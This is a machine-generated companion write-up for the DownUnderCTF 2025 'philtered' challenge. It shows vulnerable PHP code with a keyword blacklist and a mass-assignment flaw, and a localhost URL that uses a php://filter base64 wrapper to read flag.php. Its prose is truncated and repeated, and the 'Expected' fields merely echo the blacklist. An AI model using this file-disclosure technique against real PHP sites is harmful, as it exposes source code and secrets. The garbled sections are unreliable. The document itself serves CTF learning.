@@ -1,0 +1,170 @@
+# philtered
+
+> Companion write-up derived from a structured playbook.
+> Technique ID: `TECH-CE01493DF3172EE6`
+> Repository: downunderctf/Challenges_2025_Public
+> Original path: beginner/philtered/solve/WRITEUP.md
+> Source: https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/beginner/philtered/solve/WRITEUP.md
+> License: not stated
+> Validation: unverified
+> Verification: imported
+> Category: miscellaneous
+
+**Category:** `miscellaneous`
+**Subcategory:** `encoding`
+**Platform:** Challenges 2025 Public
+**Difficulty:** 
+
+## Description
+
+Philtered ============ You're given a PHP-based website with a file loading mechanism. On the surface, it looks like it only serves safe static pages such as aboutus.txt and our-values.txt. But behind the scenes, there's a mass assignment vulnerability that allows you to override internal configuration defined in the Config class, as well as some sensitive paths like allow_unsafe
+
+## Concept
+
+Philtered ============ You're given a PHP-based website with a file loading mechanism. On the surface, it looks like it only serves safe static pages such as aboutus.txt and our-values.txt. But behind the scenes, there's a mass assignment vulnerability that allows you to override internal configuration defined in the Config class, as well as some sensitive paths like allow_unsafe
+
+## Objective
+
+Reproduce the documented solution for philtered and recover the flag.
+
+## Validation Notes
+
+Extracted from a public write-up; not independently reproduced or executed in a challenge environment.
+
+## Indicators
+
+- Discovery
+- Exploiting
+- Exploiting (command 2)
+- Exploiting (command 3)
+
+## Tools
+
+file
+
+## Phases
+
+### recon: Discovery
+
+You are given access to the source code (index.php), or it’s deployed at a URL like: Checking the code will show the following, (I have added comments to explain whats going on)
+
+```php
+// Simple Config class that seems to only hold 2 values
+class Config {
+    public $path = 'information.txt';
+    public $data_folder = 'data/';
+}
+
+// A file loader class used to load files
+class FileLoader {
+    public $config; // This will be set to the config object
+    public $allow_unsafe = false; // Not allowing unsafe which is used to determine if checks are performed against the user provided values.
+    public $blacklist = ['php', 'filter', 'flag', '..', 'etc', '/', '\\']; // Can't use any of these words in the path
+
+    public function __construct() {
+        $this->config = new Config();
+    }
+
+    public function contains_blacklisted_term($value) {
+        // If its not allow_unsdafe then confirmt hat the data is good.
+        if (!$this->allow_unsafe) {
+            foreach ($this->blacklist as $term) {
+                if (stripos($value, $term) !== false) {
+                    return true;    
+                }
+            }
+        }
+        return false;
+    }
+
+    // Allows config etc changes with arrays, kinda like what prototype pollution might do, but less "deep" in the tree
+    public function assign_props($input) {
+        foreach ($input as $key => $value) {
+            if (is_array($value) && isset($this->$key)) {
+                foreach ($value as $subKey => $subValue) {
+                    if (property_exists($this->$key, $subKey)) {
+                        // Checks if the properly exists, and if it does then checks if its all good before setting it to the value
+                        if ($this->contains_blacklisted_term($subValue)) {
+                            $subValue = 'philtered.txt';
+                        }
+                        $this->$key->$subKey = $subValue;
+                    }
+                }
+            } else if (property_exists($this, $key)) {
+                // The blacklisted term needs to be checked for the current Class as well
+                if ($this->contains_blacklisted_term($value)) {
+                    $value = 'philtered.txt';
+                }
+                $this->$key = $value;
+            }
+        }
+    }
+
+    public function load() {
+        $path = $this->config->path;
+        if (!$this->allow_unsafe) {
+            $path = $this->config->data_folder . $path;
+        }
+        return @file_get_contents($path);
+    }
+}
+```
+
+### exploitation: Exploiting
+
+There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a
+
+```php
+$loader->assign_props($_GET); // Sets props, kinda like assigning a bunch of values for classes
+```
+
+**Expected:** ['php', 'filter', 'flag', '..', 'etc', '/', '\']
+
+### exploitation: Exploiting (command 2)
+
+There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a
+
+```php
+public $allow_unsafe = false;
+```
+
+**Expected:** ['php', 'filter', 'flag', '..', 'etc', '/', '\']
+
+### exploitation: Exploiting (command 3)
+
+There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a
+
+```php
+php://filter/convert.base64-encode/resource=...
+```
+
+**Expected:** ['php', 'filter', 'flag', '..', 'etc', '/', '\']
+
+### exploitation: Exploit
+
+Since the flag is in flag.php, it can be just encoded and printed: This sets: allow_unsafe = 1 — disables blacklist data_folder = php://filter/convert.base64-encode/resource= path = flag.php So the final read is: Which returns the base64-encoded contents of flag.php. The flag can then be base64 decoded.
+
+Documented artifact:
+http://localhost/index.php?allow_unsafe=1&config[data_folder]=php://filter/convert.base64-encode/resource=&config[path]=flag.php
+
+**Expected:** returns the base64-encoded contents of flag.
+
+### exploitation: Exploit (command 2)
+
+Since the flag is in flag.php, it can be just encoded and printed: This sets: allow_unsafe = 1 — disables blacklist data_folder = php://filter/convert.base64-encode/resource= path = flag.php So the final read is: Which returns the base64-encoded contents of flag.php. The flag can then be base64 decoded.
+
+```php
+file_get_contents('php://filter/convert.base64-encode/resource=flag.php');
+```
+
+**Expected:** returns the base64-encoded contents of flag.
+
+## Source
+
+- Repository: `downunderctf/Challenges_2025_Public`
+- Path: `beginner/philtered/solve/WRITEUP.md`
+- Commit: `f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b`
+- URL: https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/beginner/philtered/solve/WRITEUP.md
+
+This companion is a derived methodology document, not a copy of the
+original article. See the source URL for the author's full text.
